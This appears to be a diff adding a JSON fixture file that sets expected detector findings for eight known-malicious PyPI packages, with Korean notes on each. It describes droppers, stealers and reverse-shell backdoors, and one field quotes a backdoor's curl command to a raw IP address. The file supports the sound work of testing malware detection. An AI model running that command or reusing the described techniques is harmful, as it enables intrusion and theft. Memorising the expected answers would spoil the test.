@@ -1,0 +1,259 @@
+{
+  "fixtures": [
+    {
+      "name": "bkc_djanga",
+      "python_files": [
+        "/home/swubom/bkc_work/samples/djanga-0.1/libari/__init__.py",
+        "/home/swubom/bkc_work/samples/djanga-0.1/libari/pr.py",
+        "/home/swubom/bkc_work/samples/djanga-0.1/setup.py"
+      ],
+      "expected_finding_ids": [
+        "suspicious_network_behavior",
+        "suspicious_filesystem_behavior"
+      ],
+      "bkc_metadata": {
+        "purl": "pkg:pypi/djanga@0.1",
+        "objective": [
+          "dropper"
+        ],
+        "trigger": "install",
+        "conditional": true,
+        "condition": [
+          "operating system"
+        ],
+        "obfuscation": null,
+        "typo_target": "pkg:pypi/django",
+        "malicious_location": "setup.py",
+        "details": "Download file and persist in .bashrc"
+      },
+      "expected_finding_ids_behavior_based": [
+        "suspicious_network_behavior",
+        "suspicious_subprocess_behavior"
+      ],
+      "revision_rationale": "urlopen/http.client 로 외부 다운로드, os.chmod/os.chdir 로 .bashrc 지속성 확보. round2 시점에는 filesystem 규칙이 없어 network 만 정답이었으나, 규칙 추가 후 두 신호 모두 관찰 가능.",
+      "scoring_class": "malicious"
+    },
+    {
+      "name": "bkc_aiohttp_proxies",
+      "python_files": [
+        "/home/swubom/bkc_work/samples/aiohttp_proxies-0.8.36/aiohttp_proxies/__init__.py",
+        "/home/swubom/bkc_work/samples/aiohttp_proxies-0.8.36/aiohttp_proxies/_deprecated.py",
+        "/home/swubom/bkc_work/samples/aiohttp_proxies-0.8.36/aiohttp_proxies/connector.py",
+        "/home/swubom/bkc_work/samples/aiohttp_proxies-0.8.36/aiohttp_proxies/utils.py",
+        "/home/swubom/bkc_work/samples/aiohttp_proxies-0.8.36/setup.py"
+      ],
+      "expected_finding_ids": [
+        "oversized_python_source"
+      ],
+      "bkc_metadata": {
+        "purl": "pkg:pypi/aiohttp-proxies@0.8.36",
+        "objective": [
+          "data exfiltration"
+        ],
+        "trigger": "install",
+        "conditional": true,
+        "condition": [
+          "application state"
+        ],
+        "obfuscation": [
+          "base64"
+        ],
+        "typo_target": "pkg:pypi/aiohttp",
+        "malicious_location": "setup.py",
+        "details": "base64 로 인코딩된 Windows 바이너리를 디코딩해 설치 시 실행"
+      },
+      "expected_finding_ids_behavior_based": [
+        "suspicious_obfuscation_behavior",
+        "suspicious_subprocess_behavior"
+      ],
+      "revision_rationale": "setup.py 2.5MB. 스캔 한도 초과로 내부 분석 불가 — 크기 이상 자체가 유일하게 관찰 가능한 신호",
+      "scoring_class": "malicious"
+    },
+    {
+      "name": "bkc_colorslib",
+      "python_files": [
+        "/home/swubom/bkc_work/samples/colorslib-4.6.11/modlib/__init__.py",
+        "/home/swubom/bkc_work/samples/colorslib-4.6.11/setup.py"
+      ],
+      "expected_finding_ids": [
+        "suspicious_subprocess_behavior",
+        "suspicious_network_behavior"
+      ],
+      "bkc_metadata": {
+        "purl": "pkg:pypi/colorslib@4.6.11",
+        "objective": [
+          "dropper/loader"
+        ],
+        "trigger": "install",
+        "conditional": false,
+        "obfuscation": [
+          "none"
+        ],
+        "typo_target": null,
+        "malicious_location": "setup.py",
+        "note": "난독화 없는 평문 악성코드 — 난독화 신호 의존도 확인용"
+      },
+      "expected_finding_ids_behavior_based": [
+        "suspicious_network_behavior",
+        "suspicious_subprocess_behavior"
+      ],
+      "revision_rationale": "os.system/subprocess.run 확인. 명령 인자 문자열 분석 도입 후 인자 내 네트워크 도구 사용이 관찰됨 — dropper/loader 목적과 일치.",
+      "scoring_class": "malicious"
+    },
+    {
+      "name": "bkc_aryi",
+      "python_files": [
+        "/home/swubom/bkc_work/samples/aryi-0.1/setup.py",
+        "/home/swubom/bkc_work/samples/aryi-0.1/src/aryi.py"
+      ],
+      "expected_finding_ids": [],
+      "bkc_metadata": {
+        "purl": "pkg:pypi/aryi@0.1",
+        "objective": [
+          "data exfiltration"
+        ],
+        "trigger": "runtime",
+        "conditional": false,
+        "obfuscation": [
+          "pyarmor"
+        ],
+        "malicious_location": "src/aryi.py",
+        "details": "Discord 토큰·브라우저 저장 비밀번호 탈취 후 webhook 업로드",
+        "note": "pyarmor — AST 파싱 실패 가능. 미탐이어도 유의미한 결과"
+      },
+      "expected_finding_ids_behavior_based": [
+        "suspicious_network_behavior"
+      ],
+      "revision_rationale": "pyarmor 바이트코드. AST 상 __pyarmor__ 호출만 노출되어 관찰 가능한 위험 신호 없음 — 구조적 탐지 불가 사례",
+      "scoring_class": "known_undetectable",
+      "exclusion_reason": "pyarmor 바이트코드. AST 상 __pyarmor__ 호출만 노출되어 관찰 가능한 위험 신호가 존재하지 않음. clean 대조군이 아니라 탐지 불가 확인 사례로 분류하여 confusion matrix 에서 제외."
+    },
+    {
+      "name": "bkc_importantpackage",
+      "python_files": [
+        "/home/swubom/bkc_work/samples/importantpackage-0.1.22/setup.py",
+        "/home/swubom/bkc_work/samples/importantpackage-0.1.22/src/importantpackage/__init__.py"
+      ],
+      "expected_finding_ids": [
+        "suspicious_subprocess_behavior"
+      ],
+      "bkc_metadata": {
+        "purl": "pkg:pypi/importantpackage@0.1.22",
+        "objective": [
+          "backdoor"
+        ],
+        "trigger": "runtime",
+        "conditional": false,
+        "obfuscation": null,
+        "malicious_location": "__init__.py & program.py",
+        "details": "trevorc2 리버스셸, 정상 CDN 트래픽으로 위장",
+        "note": "악성 파일 2개 — 위치 정확도 부분점수 대상"
+      },
+      "expected_finding_ids_behavior_based": [
+        "suspicious_network_behavior",
+        "suspicious_subprocess_behavior"
+      ],
+      "revision_rationale": "os.system 확인. 'https'는 문자열 리터럴이며 네트워크 호출 아님",
+      "scoring_class": "malicious"
+    },
+    {
+      "name": "bkc_fakessh",
+      "python_files": [
+        "/home/swubom/bkc_work/samples/fakessh-0.7.5/fakessh/__init__.py",
+        "/home/swubom/bkc_work/samples/fakessh-0.7.5/fakessh/__main__.py",
+        "/home/swubom/bkc_work/samples/fakessh-0.7.5/setup.py"
+      ],
+      "expected_finding_ids": [
+        "suspicious_network_behavior",
+        "suspicious_subprocess_behavior"
+      ],
+      "bkc_metadata": {
+        "purl": "pkg:pypi/fakessh@0.7.5",
+        "objective": [
+          "backdoor"
+        ],
+        "trigger": "install",
+        "conditional": false,
+        "obfuscation": null,
+        "typo_target": "pkg:pypi/fake-ssh",
+        "malicious_location": "setup.py",
+        "details": "curl -qs http://34.69.215.243:8000/hi",
+        "note": "curl 은 문자열 인자 — network 규칙은 호출명만 보므로 미탐 예상"
+      },
+      "expected_finding_ids_behavior_based": [
+        "suspicious_subprocess_behavior",
+        "suspicious_network_behavior"
+      ],
+      "revision_rationale": "paramiko/socket(패키지 정상 기능), os.system(악성 curl 호출)",
+      "scoring_class": "malicious"
+    },
+    {
+      "name": "bkc_bs4tools",
+      "python_files": [
+        "/home/swubom/bkc_work/samples/bs4tools-0.0.1/bs4tools/__init__.py",
+        "/home/swubom/bkc_work/samples/bs4tools-0.0.1/bs4tools/bs4tools.py",
+        "/home/swubom/bkc_work/samples/bs4tools-0.0.1/setup.py"
+      ],
+      "expected_finding_ids": [
+        "suspicious_subprocess_behavior"
+      ],
+      "bkc_metadata": {
+        "purl": "pkg:pypi/bs4tools@0.0.1",
+        "objective": [
+          "backdoor"
+        ],
+        "trigger": "runtime",
+        "conditional": false,
+        "obfuscation": null,
+        "typo_target": "pkg:pypi/beautifulsoup4",
+        "malicious_location": "bs4tools/bs4tools.py",
+        "details": "Telegram 캐시 탈취, Windows 원격 데스크톱 계정 추가"
+      },
+      "expected_finding_ids_behavior_based": [
+        "suspicious_network_behavior",
+        "suspicious_subprocess_behavior"
+      ],
+      "revision_rationale": "subprocess.Popen 확인. setup.py에는 위험 호출 없고 악성 코드는 bs4tools/bs4tools.py에 위치",
+      "scoring_class": "malicious"
+    },
+    {
+      "name": "bkc_aiotoolbox",
+      "python_files": [
+        "/home/swubom/bkc_work/samples/aiotoolbox-1.5.2/aiotoolbox/__init__.py",
+        "/home/swubom/bkc_work/samples/aiotoolbox-1.5.2/aiotoolbox/compat.py",
+        "/home/swubom/bkc_work/samples/aiotoolbox-1.5.2/aiotoolbox/context.py",
+        "/home/swubom/bkc_work/samples/aiotoolbox-1.5.2/aiotoolbox/defer.py",
+        "/home/swubom/bkc_work/samples/aiotoolbox-1.5.2/aiotoolbox/fork.py",
+        "/home/swubom/bkc_work/samples/aiotoolbox-1.5.2/aiotoolbox/func.py",
+        "/home/swubom/bkc_work/samples/aiotoolbox-1.5.2/aiotoolbox/iter.py",
+        "/home/swubom/bkc_work/samples/aiotoolbox-1.5.2/aiotoolbox/server.py",
+        "/home/swubom/bkc_work/samples/aiotoolbox-1.5.2/aiotoolbox/timer.py",
+        "/home/swubom/bkc_work/samples/aiotoolbox-1.5.2/setup.py"
+      ],
+      "expected_finding_ids": [
+        "suspicious_network_behavior",
+        "suspicious_subprocess_behavior"
+      ],
+      "bkc_metadata": {
+        "purl": "pkg:pypi/aiotoolbox@1.5.2",
+        "objective": [
+          "data exfiltration"
+        ],
+        "trigger": "install",
+        "conditional": true,
+        "obfuscation": [
+          "obfuscated"
+        ],
+        "malicious_location": "setup.py",
+        "note": "asyncio-proxy 가 의존성으로 끌어오던 stealer 본체"
+      },
+      "expected_finding_ids_behavior_based": [
+        "suspicious_obfuscation_behavior",
+        "suspicious_network_behavior"
+      ],
+      "revision_rationale": "requests.get, os.system 확인. decode_exec 패턴은 미확인",
+      "scoring_class": "malicious"
+    }
+  ],
+  "revision_note": "round1: BKC 메타데이터의 공격 목적(objective)에 근거한 정답. round2: 압축 해제된 Python 소스에서 실제로 관찰 가능한 신호에 근거한 정답. 두 정답의 차이 자체가 '공격 목적과 코드 수준 관찰 신호의 불일치'를 보여준다."
+}
